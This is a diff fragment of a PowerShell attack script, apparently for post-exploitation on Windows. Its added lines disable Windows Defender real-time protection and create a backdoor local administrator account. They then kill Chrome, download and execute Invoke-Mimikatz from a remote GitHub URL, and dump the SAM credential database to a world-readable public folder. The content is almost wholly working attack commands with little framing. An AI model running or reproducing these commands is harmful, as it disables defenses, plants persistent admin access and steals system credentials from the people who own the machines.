@@ -31,25 +31,42 @@ End Script:
 
 
 ``#Disables Windows Defender
+
 ``Set-MpPreference -DisableRealtimeMonitoring $true
 
+
 ``#Creates New Admin User
+
 ``$Username = "Attacker"
+
 ``$Password = ConvertTo-SecureString "P@ssw0rd" -AsPlainText -Force
+
 ``$FullName = "Hacker Man"
+
 ``$Description = "I AM SCARY BOOOOOO"
+
 ``$User = New-LocalUser -Name $Username -Password $Password -FullName $FullName -Description $Description
+
 ``Add-LocalGroupMember -Group "Administrators" -Member $Username
 
+
 ``# Stops the chrome process
+
 ``# Get the process ID of Google Chrome
+
 ``$chromeProcess = Get-Process -Name chrome
+
 ``# Stop the process
+
 ``Stop-Process -Id $chromeProcess.Id
 
+
 ``#Uses Mimikatz to find the systems credentials and then it exports it to a file that that is public to all users (just in case the user you make has a ``hard time getting admin)
+
 ``iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/dievus/PowerShellForPentesters/main/Tools/Invoke-Mimikatz.ps1')
+
 ``Invoke-Mimikatz -Command token::elevate | out-null
+
 ``Invoke-Mimikatz -Command lsadump::sam | Out-File -FilePath C:\Users\Public\Documents\file.txt
 
 
